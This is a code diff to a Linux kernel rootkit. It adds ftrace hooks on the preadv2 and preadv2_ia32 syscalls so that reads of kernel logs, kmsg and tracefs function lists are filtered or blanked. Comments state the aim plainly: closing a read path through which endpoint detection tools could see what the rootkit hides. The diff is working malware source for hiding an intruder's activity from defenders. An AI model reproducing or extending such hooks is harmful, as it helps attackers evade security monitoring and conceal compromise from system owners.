@@ -29,6 +29,9 @@ static asmlinkage ssize_t (*orig_pread64)(const struct pt_regs *regs);
 static asmlinkage ssize_t (*orig_pread64_ia32)(const struct pt_regs *regs);
 static asmlinkage ssize_t (*orig_preadv)(const struct pt_regs *regs);
 static asmlinkage ssize_t (*orig_preadv_ia32)(const struct pt_regs *regs);
+/* v8.6 (L4) */
+static asmlinkage ssize_t (*orig_preadv2)(const struct pt_regs *regs);
+static asmlinkage ssize_t (*orig_preadv2_ia32)(const struct pt_regs *regs);
 static asmlinkage ssize_t (*orig_readv)(const struct pt_regs *regs);
 static asmlinkage ssize_t (*orig_readv_ia32)(const struct pt_regs *regs);
 static int (*orig_sched_debug_show)(struct seq_file *m, void *v);
@@ -1953,6 +1956,72 @@ static notrace noinline asmlinkage ssize_t hook_preadv(const struct pt_regs *reg
     }
 }
 
+/* v8.6 (L4): preadv2 (syscall 327) was in no hook table — an EDR reading
+ * kern.log via preadv2 bypassed every filter. Same shape as preadv. */
+static notrace noinline asmlinkage ssize_t hook_preadv2(const struct pt_regs *regs) {
+    struct file *file;
+    const char *filename;
+    bool is_kmsg;
+    int fd = regs->di;
+    struct iovec __user *iov = (struct iovec __user *)regs->si;
+    ssize_t orig_res, filtered;
+
+    if (!orig_preadv2 || !iov)
+        return -EFAULT;
+
+    file = fget(fd);
+    if (!file)
+        return orig_preadv2(regs);
+
+    if (should_blank_tracefs()) {
+        if (is_tracefs_list_file(file, "available_filter_functions") ||
+            is_tracefs_list_file(file, "available_filter_functions_addrs")) {
+            struct iovec iov0;
+            ssize_t got = -1;
+            if (copy_from_user(&iov0, iov, sizeof(iov0)) == 0)
+                got = aff_cache_serve(file, iov0.iov_base, iov0.iov_len);
+            if (got >= 0) { fput(file); return got; }
+            fput(file);
+            return 0;
+        }
+        if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
+            fput(file);
+            return 0;
+        }
+    }
+
+    filename = file->f_path.dentry ? file->f_path.dentry->d_name.name : NULL;
+    if (!should_filter_file(filename)) {
+        fput(file);
+        return orig_preadv2(regs);
+    }
+
+    orig_res = orig_preadv2(regs);
+    if (orig_res <= 0) {
+        fput(file);
+        return orig_res;
+    }
+
+    is_kmsg = is_kmsg_device(filename);
+    {
+        struct iovec *iov_copy = kmalloc(sizeof(*iov_copy), GFP_KERNEL);
+        if (!iov_copy) {
+            fput(file);
+            return orig_res;
+        }
+        if (copy_from_user(iov_copy, iov, sizeof(*iov_copy))) {
+            kfree(iov_copy);
+            fput(file);
+            return orig_res;
+        }
+        filtered = is_kmsg ? filter_kmsg_line(iov_copy->iov_base, orig_res)
+                           : filter_buffer_content(iov_copy->iov_base, orig_res);
+        kfree(iov_copy);
+        fput(file);
+        return filtered;
+    }
+}
+
 static notrace noinline asmlinkage ssize_t hook_preadv_ia32(const struct pt_regs *regs) {
     struct file *file;
     const char *filename;
@@ -1992,6 +2061,88 @@ static notrace noinline asmlinkage ssize_t hook_preadv_ia32(const struct pt_regs
     }
 
     orig_res = orig_preadv_ia32(regs);
+    if (orig_res <= 0) {
+        fput(file);
+        return orig_res;
+    }
+
+    is_kmsg = is_kmsg_device(filename);
+    if (is_kmsg) {
+        /* HARDENED_USERCOPY (Ubuntu 5.4/5.15): stack buffers passed to
+         * copy_from_user in ftrace-hooked functions fail the frame-based
+         * object-size check. Use kmalloc'd memory. */
+        struct iovec *iov_copy = kmalloc(sizeof(*iov_copy), GFP_KERNEL);
+        if (!iov_copy) {
+            fput(file);
+            return orig_res;
+        }
+        if (copy_from_user(iov_copy, iov, sizeof(*iov_copy))) {
+            kfree(iov_copy);
+            fput(file);
+            return orig_res;
+        }
+        filtered = filter_kmsg_line(iov_copy->iov_base, orig_res);
+        kfree(iov_copy);
+        fput(file);
+        return filtered;
+    }
+
+    {
+        struct iovec *iov_copy = kmalloc(sizeof(*iov_copy), GFP_KERNEL);
+        if (!iov_copy) {
+            fput(file);
+            return orig_res;
+        }
+        if (copy_from_user(iov_copy, iov, sizeof(*iov_copy))) {
+            kfree(iov_copy);
+            fput(file);
+            return orig_res;
+        }
+        filtered = filter_buffer_content(iov_copy->iov_base, orig_res);
+        kfree(iov_copy);
+        fput(file);
+        return filtered;
+    }
+}
+static notrace noinline asmlinkage ssize_t hook_preadv2_ia32(const struct pt_regs *regs) {
+    struct file *file;
+    const char *filename;
+    bool is_kmsg;
+    int fd = regs->bx;
+    struct iovec __user *iov = (struct iovec __user *)regs->cx;
+    ssize_t orig_res, filtered;
+
+    if (!orig_preadv2_ia32 || !iov)
+        return -EFAULT;
+
+    file = fget(fd);
+    if (!file)
+        return orig_preadv2_ia32(regs);
+
+    if (should_blank_tracefs()) {
+        if (is_tracefs_list_file(file, "available_filter_functions") ||
+            is_tracefs_list_file(file, "available_filter_functions_addrs")) {
+            struct iovec iov0;
+            ssize_t got = -1;
+            if (copy_from_user(&iov0, iov, sizeof(iov0)) == 0)
+                got = aff_cache_serve(file, iov0.iov_base, iov0.iov_len);
+            if (got >= 0) { fput(file); return got; }
+            fput(file);
+            return 0;
+        }
+        if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
+            fput(file);
+            return 0;
+        }
+    }
+
+    filename = file->f_path.dentry ? file->f_path.dentry->d_name.name : NULL;
+    if (!should_filter_file(filename)) {
+        fput(file);
+        return orig_preadv2_ia32(regs);
+    }
+
+    orig_res = orig_preadv2_ia32(regs);
     if (orig_res <= 0) {
         fput(file);
         return orig_res;
@@ -2343,6 +2494,10 @@ static struct ftrace_hook hooks[] = {
     HOOK("__ia32_sys_readv", hook_readv_ia32, &orig_readv_ia32),
     HOOK("__x64_sys_preadv", hook_preadv, &orig_preadv),
     HOOK("__ia32_sys_preadv", hook_preadv_ia32, &orig_preadv_ia32),
+    /* v8.6 (L4): preadv2 was unhooked — a read path that bypassed all
+     * filtering. Available on all targets (kernel >= 4.6). */
+    HOOK("__x64_sys_preadv2", hook_preadv2, &orig_preadv2),
+    HOOK("__ia32_sys_preadv2", hook_preadv2_ia32, &orig_preadv2_ia32),
     HOOK("do_syslog", hook_do_syslog, &orig_do_syslog),
     HOOK("sched_debug_show", hook_sched_debug_show, &orig_sched_debug_show),
 };
